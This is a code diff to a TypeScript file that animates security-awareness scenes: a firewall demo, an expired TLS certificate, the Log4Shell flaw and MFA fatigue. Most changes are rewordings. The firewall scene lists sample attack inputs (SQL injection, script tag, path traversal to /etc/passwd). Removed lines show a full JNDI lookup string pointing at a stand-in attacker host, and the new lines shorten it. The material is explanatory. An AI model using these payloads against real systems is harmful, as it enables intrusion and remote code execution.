@@ -1275,7 +1275,7 @@ export function initScenes(scenesRoot: HTMLElement) {
     const allowedEl = waf.querySelector<HTMLElement>("[data-waf-allowed]")!;
     const hint = waf.querySelector<HTMLElement>("[data-waf-hint]")!;
     const good = ["GET /", "GET /pricing", "POST /login", "GET /docs"];
-    const bad = ["' OR 1=1 --", "<script>", "../../etc/passwd", "${jndi:ldap}"];
+    const bad = ["' OR 1=1 --", "<script>", "../../etc/passwd", "${jndi:…}"];
     let blocked = 0;
     let allowed = 0;
     let lane = 0;
@@ -2126,14 +2126,13 @@ export function initScenes(scenesRoot: HTMLElement) {
     [
       { status: "api.acme.com cert: 30 days left", hint: "there's a calendar reminder", next: "Snooze the reminder" },
       { status: "cert: 2 days left", hint: "snoozed 28 times", next: "It's Saturday now" },
-      { status: "NET::ERR_CERT_DATE_INVALID", hint: "every customer, at once", next: "Renew it and automate it" },
+      { status: "certificate expired. api is down.", hint: "every customer, at once", next: "Renew it and automate it" },
       { status: "cert: renews itself every 60 days", hint: "a cron and an ACME client. never again.", next: "Reset" },
     ],
     undefined,
     (el, step) => {
       put(el, "tlscd", "days", ["30", "2", "0", "90"][step]);
-      put(el, "tlscd", "bar", step === 2 ? "⚠︎ Not secure" : "🔒︎ api.acme.com");
-      put(el, "tlscd", "body", step === 2 ? "Your connection is not private" : "Welcome back");
+      put(el, "tlscd", "body", step === 2 ? "api: down, certificate expired" : "api: operational");
     },
   );
 
@@ -2142,9 +2141,9 @@ export function initScenes(scenesRoot: HTMLElement) {
     "log4j",
     [
       { line: "username: alice", status: "logger: log4j 2.14", hint: "logging a username. harmless.", next: "Try another username" },
-      { line: "username: ${jndi:ldap://evil.example/x}", status: "log4j: looking it up…", hint: "the logger fetched code from the internet", next: "Find every log4j" },
-      { line: "username: ${jndi:ldap://evil.example/x}", status: "log4j found in 214 jars", hint: "including the vendor's appliance", next: "Patch to 2.17.1" },
-      { line: "username: ${jndi:ldap://evil.example/x}", status: "patched: 214 of 214", hint: "it was a Friday in December", next: "Reset" },
+      { line: "username: ${jndi:…}", status: "log4j: looking it up…", hint: "the logger fetched code from the internet", next: "Find every log4j" },
+      { line: "username: ${jndi:…}", status: "log4j found in 214 jars", hint: "including the vendor's appliance", next: "Patch to 2.17.1" },
+      { line: "username: ${jndi:…}", status: "patched: 214 of 214", hint: "it was a Friday in December", next: "Reset" },
     ],
     "[data-log4j-line]",
     (el, step) => {
@@ -2158,12 +2157,12 @@ export function initScenes(scenesRoot: HTMLElement) {
     "mfa",
     [
       { status: "MFA: push notifications", hint: "secure by default", next: "3 AM: one push" },
-      { status: "Approve sign-in? ×47", hint: "someone has the password", next: "Approve, to make it stop" },
-      { status: "approved. the attacker is in.", hint: "that's MFA fatigue", next: "Use number matching" },
+      { status: "MFA pushes since 3 AM: 47", hint: "someone has the password", next: "Accept one, to make it stop" },
+      { status: "push accepted. the attacker is in.", hint: "that's MFA fatigue", next: "Use number matching" },
       { status: "enter the number shown: 42", hint: "and hardware keys for admins", next: "Reset" },
     ],
     undefined,
-    (el, step) => put(el, "mfa", "screen", ["🔒︎", "47 requests", "Approved", "42"][step]),
+    (el, step) => put(el, "mfa", "screen", ["🔒︎", "47 pushes", "accepted", "42"][step]),
   );
 
   /* 90. Dependency confusion. */
